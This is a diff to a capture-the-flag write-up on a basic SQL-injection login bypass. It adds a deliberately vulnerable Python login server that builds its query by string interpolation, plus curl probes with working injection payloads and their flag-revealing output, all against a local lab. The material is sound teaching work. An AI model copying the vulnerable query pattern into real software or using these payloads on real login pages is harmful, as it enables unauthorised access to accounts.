@@ -7,7 +7,7 @@ tags:
   - sql-injection
   - beginner
   - authentication-bypass
-updated: 2026-11-07
+updated: 2026-12-01
 ---
 
 # 🌐 Sample Web Challenge: SQL Injection Basic
@@ -19,6 +19,20 @@ updated: 2026-11-07
 **Team**: Team Example
 **Author**: CTF Guide
 **Date**: 2024-01-15
+
+## Table of Contents
+
+1. [Challenge Summary](#-challenge-summary)
+2. [Analysis](#-analysis)
+3. [Solution Approach](#-solution-approach)
+4. [Technical Details](#-technical-details)
+5. [The Solution](#-the-solution)
+6. [Flag](#-flag)
+7. [Reflection](#-reflection)
+8. [References](#-references)
+9. [Acknowledgments](#-acknowledgments)
+10. [Challenge Rating](#-challenge-rating)
+11. [Appendix](#-appendix)
 
 ---
 
@@ -47,7 +61,7 @@ URL: http://challenge.example.com:1337/login
 Let's start by examining the login page:
 
 ```text
-$ curl -s http://challenge.example.com:1337/login | grep -i form
+$ curl -s http://challenge.example.com:1337/login | grep -iE 'form|input'
 <form method="POST" action="/login">
   <input type="text" name="username" placeholder="Username" required>
   <input type="password" name="password" placeholder="Password" required>
@@ -266,6 +280,124 @@ except (VerificationError, InvalidHashError):  # wrong password or corrupt store
     authenticated = False
 ```
 
+### How the Challenge Was Built
+The service is a standard-library-only server (`http.server` + `sqlite3`): GET returns the form, POST builds the query by string interpolation exactly as the "Vulnerable Code" block shows and answers with the bare message as the response body. `challenge.example.com` in the transcripts above stands for `127.0.0.1:1337`. Save as `login_server.py` and run `python3 login_server.py`:
+
+```python
+#!/usr/bin/env python3
+"""Vulnerable login page for the "Web Login Bypass" sample challenge.
+
+Standard library only (http.server + sqlite3). The login query is built by
+string interpolation, exactly as the writeup's "Vulnerable Code" block shows,
+and the raw SQLite error text is echoed back to the client.
+
+Run: python3 login_server.py   (listens on 127.0.0.1:1337)
+"""
+import sqlite3
+from http.server import BaseHTTPRequestHandler, HTTPServer
+from urllib.parse import parse_qs
+
+HOST, PORT = "127.0.0.1", 1337
+FLAG = "flag{sql_injection_basic_bypass_123}"
+
+LOGIN_PAGE = """<!DOCTYPE html>
+<html>
+<head><title>Admin Panel</title></head>
+<body>
+<h2>Admin Login</h2>
+<form method="POST" action="/login">
+  <input type="text" name="username" placeholder="Username" required>
+  <input type="password" name="password" placeholder="Password" required>
+  <input type="submit" value="Login">
+</form>
+</body>
+</html>
+"""
+
+DB = sqlite3.connect(":memory:")
+DB.row_factory = sqlite3.Row
+DB.executescript("""
+CREATE TABLE users (id INTEGER PRIMARY KEY, username TEXT, password TEXT);
+INSERT INTO users (username, password) VALUES ('admin', 'S3cr3t-P@ss');
+INSERT INTO users (username, password) VALUES ('test', 'test123');
+""")
+
+
+class LoginHandler(BaseHTTPRequestHandler):
+    def _send(self, status, body, content_type):
+        data = body.encode()
+        self.send_response(status)
+        self.send_header("Content-Type", content_type)
+        self.send_header("Content-Length", str(len(data)))
+        self.end_headers()
+        self.wfile.write(data)
+
+    def do_GET(self):
+        if self.path.split("?")[0] != "/login":
+            return self._send(404, "Not Found", "text/plain")
+        self._send(200, LOGIN_PAGE, "text/html")
+
+    def do_POST(self):
+        length = int(self.headers.get("Content-Length") or 0)
+        form = parse_qs(self.rfile.read(length).decode("latin-1"))
+        username = form.get("username", [""])[0]
+        password = form.get("password", [""])[0]
+
+        # Vulnerable: user input is interpolated straight into the SQL string
+        query = f"SELECT * FROM users WHERE username = '{username}' AND password = '{password}';"
+        try:
+            row = DB.execute(query).fetchone()
+        except sqlite3.Error as exc:
+            message = f"SQL error: {exc}"
+        else:
+            message = f"Welcome {row['username']}! Flag: {FLAG}" if row else "Invalid credentials"
+        self._send(200, message, "text/plain")
+
+
+if __name__ == "__main__":
+    server = HTTPServer((HOST, PORT), LoginHandler)
+    print(f"Serving on http://{HOST}:{PORT}/login")
+    server.serve_forever()
+```
+
+Initial reconnaissance against it (the command as fixed above):
+
+```text
+$ curl -s http://127.0.0.1:1337/login | grep -iE 'form|input'
+<form method="POST" action="/login">
+  <input type="text" name="username" placeholder="Username" required>
+  <input type="password" name="password" placeholder="Password" required>
+  <input type="submit" value="Login">
+</form>
+```
+
+The four POST probes. The `Response: "…"` lines in the main text are these bodies verbatim:
+
+```text
+$ curl -s -X POST http://127.0.0.1:1337/login -d "username=test&password=test"
+Invalid credentials
+
+$ curl -s -X POST http://127.0.0.1:1337/login -d "username=admin'&password=test"
+SQL error: near "test": syntax error
+
+$ curl -s -X POST http://127.0.0.1:1337/login -d "username=admin'--&password=anything"
+Welcome admin! Flag: flag{sql_injection_basic_bypass_123}
+
+$ curl -s -X POST http://127.0.0.1:1337/login -d "username=admin' OR '1'='1'--&password=test"
+Welcome admin! Flag: flag{sql_injection_basic_bypass_123}
+```
+
+`SQL error:` is the server's prefix; the rest is the unmodified `sqlite3.OperationalError` text (Python 3.12, SQLite library 3.45.1). `exploit.sh` needs only its `URL=` line pointed at the local host, and then prints the Execution Output above exactly:
+
+```text
+$ sed 's/challenge\.example\.com/127.0.0.1/' exploit.sh > exploit.local.sh && bash exploit.local.sh
+Attempting SQL injection...
+Response: Welcome admin! Flag: flag{sql_injection_basic_bypass_123}
+Flag found: flag{sql_injection_basic_bypass_123}
+```
+
+The OR-based payloads in "Other Payloads That Work" all behave as listed against this server; with its three-column `users` table the UNION payload also returns the flag, but greets the injected row (`Welcome 2! Flag: flag{sql_injection_basic_bypass_123}`) because SQLite sorts the integer row before the text one.
+
 ---
 
 **Completion Time**: `15 minutes`
@@ -275,4 +407,4 @@ except (VerificationError, InvalidHashError):  # wrong password or corrupt store
 
 ---
 
-**Last Updated:** 2026-11-07
+**Last Updated:** 2026-12-01
